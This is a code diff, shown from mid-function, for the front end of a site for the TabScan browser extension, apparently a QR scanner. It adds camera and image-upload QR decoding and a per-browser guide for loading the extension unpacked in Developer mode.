-        btn.textContent = "Copied!";
-        window.setTimeout(() => {
-          btn.textContent = originalText;
-        }, 1600);
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "environment", width: { ideal: 960 } },
+          audio: false,
+        });
+        state.camStream = stream;
+        video.srcObject = stream;
+        await video.play();
+        $("cam-placeholder").hidden = true;
+        $("cam-start-btn").disabled = true;
+        $("cam-stop-btn").disabled = false;
+        $("cam-status-pill").textContent = "Scanning live video...";
+
+        state.camTimer = window.setInterval(async () => {
+          if (!video.videoWidth || !video.videoHeight) return;
+          const scale = Math.min(1, 720 / Math.max(video.videoWidth, video.videoHeight));
+          const w = Math.max(64, Math.round(video.videoWidth * scale));
+          const h = Math.max(64, Math.round(video.videoHeight * scale));
+          canvas.width = w;
+          canvas.height = h;
+          ctx.drawImage(video, 0, 0, w, h);
+          const decoded = await decodeDual(w, h);
+          if (decoded) handleDecoded(decoded);
+        }, 320);
       } catch {
-        btn.textContent = url;
+        $("cam-status-pill").textContent = "Camera blocked — try Upload QR Photo";
       }
     });
-  });
-}
 
-document.addEventListener("DOMContentLoaded", () => {
-  seedInitialData();
-  initMotionsAndParallax();
-  initDownloadsSection();
-  initHeroShowcase();
-  initSandbox();
-  initCameraScanner();
-  initReplica();
-  initInstallModal();
-});
+    $("cam-stop-btn")?.addEventListener("click", stopCam);
+
+    $("cam-upload-input")?.addEventListener("change", (e) => {
+      const file = e.target.files?.[0];
+      if (!file) return;
+      const reader = new FileReader();
+      reader.onload = () => {
+        const img = new Image();
+        img.onload = async () => {
+          const pad = 20;
+          const scale = Math.min(1, 1100 / Math.max(img.width, img.height));
+          const dw = Math.max(64, Math.round(img.width * scale));
+          const dh = Math.max(64, Math.round(img.height * scale));
+          canvas.width = dw + pad * 2;
+          canvas.height = dh + pad * 2;
+          ctx.fillStyle = "#ffffff";
+          ctx.fillRect(0, 0, canvas.width, canvas.height);
+          ctx.drawImage(img, pad, pad, dw, dh);
+          let decoded = await decodeDual(canvas.width, canvas.height);
+          if (!decoded) {
+            canvas.width = dw;
+            canvas.height = dh;
+            ctx.drawImage(img, 0, 0, dw, dh);
+            decoded = await decodeDual(dw, dh);
+          }
+          if (decoded) {
+            handleDecoded(decoded);
+          } else {
+            $("cam-status-pill").textContent = "No readable QR found in image";
+          }
+        };
+        img.src = String(reader.result || "");
+      };
+      reader.readAsDataURL(file);
+      e.target.value = "";
+    });
+
+    $("cam-open-btn")?.addEventListener("click", () => {
+      if (state.currentCamAnalysis) openTargetSafely(state.currentCamAnalysis);
+    });
+
+    renderCamRecent();
+  }
+
+  /* ==========================================================================
+     6. DEDICATED MULTI-BROWSER DOWNLOADS PAGE LOGIC
+     ========================================================================== */
+  const BROWSER_GUIDES = {
+    chrome: {
+      name: "Google Chrome",
+      url: "chrome://extensions",
+      devNote: "Enable the Developer mode switch in the top-right corner of the extensions page.",
+    },
+    brave: {
+      name: "Brave Browser",
+      url: "brave://extensions",
+      devNote: "Toggle Developer mode ON in the top-right corner of Brave's extensions page.",
+    },
+    edge: {
+      name: "Microsoft Edge",
+      url: "edge://extensions",
+      devNote: "Turn on Developer mode in the left-hand sidebar (or top-right depending on Edge version).",
+    },
+    arc: {
+      name: "Arc Browser",
+      url: "arc://extensions",
+      devNote: "Enable Developer mode in the top-right corner, then load the extracted TabScan folder.",
+    },
+    opera: {
+      name: "Opera & Opera GX",
+      url: "opera://extensions",
+      devNote: "Enable Developer mode at the top-right of Opera's extensions manager, then click Load unpacked.",
+    },
+    vivaldi: {
+      name: "Vivaldi",
+      url: "vivaldi://extensions",
+      devNote: "Enable Developer mode in the top-right of Vivaldi's extensions view and select the extracted folder.",
+    },
+  };
+
+  function initDownloadsPage() {
+    const guideBox = $("install-guide-box");
+    if (!guideBox) return;
+
+    function selectBrowser(key) {
+      const info = BROWSER_GUIDES[key] || BROWSER_GUIDES.chrome;
+      document.querySelectorAll("[data-browser-card]").forEach((card) => {
+        card.classList.toggle("is-selected", card.dataset.browserCard === key);
+      });
+      $("guide-browser-tag").textContent = `GUIDED INSTALL \u2022 ${info.name.toUpperCase()}`;
+      $("guide-browser-title").textContent = `Installing TabScan in ${info.name}`;
+      $("guide-ext-url").textContent = info.url;
+      $("guide-dev-note").textContent = info.devNote;
+      const copyBtn = $("guide-copy-btn");
+      if (copyBtn) {
+        copyBtn.dataset.copyUrl = info.url;
+        copyBtn.querySelector("span").textContent = `Copy ${info.url}`;
+      }
+    }
+
+    document.querySelectorAll("[data-browser-select]").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        selectBrowser(btn.dataset.browserSelect);
+        guideBox.scrollIntoView({ behavior: "smooth", block: "nearest" });
+      });
+    });
+
+    document.querySelectorAll("[data-copy-url], #guide-copy-btn").forEach((btn) => {
+      btn.addEventListener("click", async () => {
+        const url = btn.dataset.copyUrl || $("guide-ext-url")?.textContent || "chrome://extensions";
+        const labelSpan = btn.querySelector("span");
+        const prev = labelSpan ? labelSpan.textContent : btn.textContent;
+        try {
+          await navigator.clipboard.writeText(url);
+          if (labelSpan) labelSpan.textContent = `Copied ${url}!`;
+          else btn.textContent = "Copied!";
+        } catch {
+          if (labelSpan) labelSpan.textContent = url;
+          else btn.textContent = url;
+        }
+        window.setTimeout(() => {
+          if (labelSpan) labelSpan.textContent = prev;
+          else btn.textContent = prev;
+        }, 1600);
+      });
+    });
+
+    selectBrowser("chrome");
+  }
+
+  document.addEventListener("DOMContentLoaded", () => {
+    initGlobalChrome();
+    initHeroCircularWheel();
+    initStickyFeatures();
+    initTechDial();
+    initTestbench();
+    initDownloadsPage();
+  });
 })();
